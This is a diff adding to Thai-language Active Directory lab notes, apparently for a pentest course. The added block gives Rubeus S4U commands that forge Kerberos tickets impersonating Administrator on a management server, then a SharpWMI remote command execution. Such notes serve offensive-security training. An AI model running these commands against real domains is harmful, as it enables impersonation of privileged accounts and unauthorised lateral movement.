@@ -51,6 +51,28 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args s4u /user:dcorp-admins
 /ptt                       → แปะตั๋วเข้า memory ทันที
 ```
 
+```
+# ticket 1
+Rubeus.exe s4u /user:STUDVM$
+               /aes256:[hash]
+               /msdsspn:CIFS/mgmtsrv.tech.finance.corp
+               /altservice:host
+               /impersonateuser:Administrator
+               /ptt
+
+# ticket 2
+Rubeus.exe s4u /user:STUDVM$
+               /aes256:[hash]
+               /msdsspn:CIFS/mgmtsrv.tech.finance.corp
+               /altservice:rpcss
+               /impersonateuser:Administrator
+               /ptt
+
+# รัน command ได้เลย
+SharpWMI.exe action=exec computername=mgmtsrv.tech.finance.corp
+             command="cmd.exe /c whoami"
+```
+
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
 
 - ตั๋วที่บอกว่า **"Administrator ต้องการเข้าถึง CIFS service บน sql01"** — ทั้งที่ Administrator ไม่รู้เรื่องด้วยซ้ำว่าเราแอบอ้างชื่อเขา
